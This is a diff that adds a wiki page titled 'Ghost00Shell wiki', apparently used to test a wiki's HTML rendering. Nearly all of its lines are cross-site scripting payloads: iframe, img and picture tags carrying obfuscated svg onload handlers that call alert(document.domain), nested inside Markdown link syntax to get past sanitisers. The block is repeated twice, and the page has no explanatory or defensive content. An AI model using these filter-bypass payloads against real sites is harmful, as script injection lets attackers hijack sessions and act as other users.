@@ -1,0 +1,29 @@
+=head3 [g.png](<iframe src=g.png></iframe>)
+
+=head3 _Welcome to the Ghost00Shell wiki!
+=head3 <iframe  src="(g)[<img src=(g.png)[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)]"></iframe>
+
+=head3 <figure class="video_container">
+=head3 <iframe src="(g.png)[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)]"></iframe>
+=head3 </figure>
+=head3 <img src=(g.png)[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)]">
+=head3 <picture>
+=head3   <source media="(prefers-color-scheme: dark)" srcset="(g.png)[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)]">
+=head3   <img alt="/(g)[<img src=g>"><svg%0donload="window[%27alert%27]"(document.domain)>]/" src="(g)[<<img src=g>"[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)>].png">
+=head3 </picture>_
+
+
+=head3 ***
+=head3 Welcome to the Ghost00Shell wiki!
+=head3 <iframe  src="(g)[<img src=(g.png)[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)]"></iframe>
+
+=head3 <figure class="video_container">
+=head3 <iframe src="(g.png)[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)]"></iframe>
+=head3 </figure>
+=head3 <img src=(g.png)[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)]">
+=head3 <picture>
+=head3   <source media="(prefers-color-scheme: dark)" srcset="(g.png)[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)]">
+=head3   <img alt="/(g)[<img src=g>"><svg%0donload="window[%27alert%27]"(document.domain)>]/" src="(g)[<<img src=g>"[<svg%0donload="window[%27alert%27]"(document.domain)(g.png)>].png">
+=head3 </picture>
+
+=head3 ![g.png](g.png)
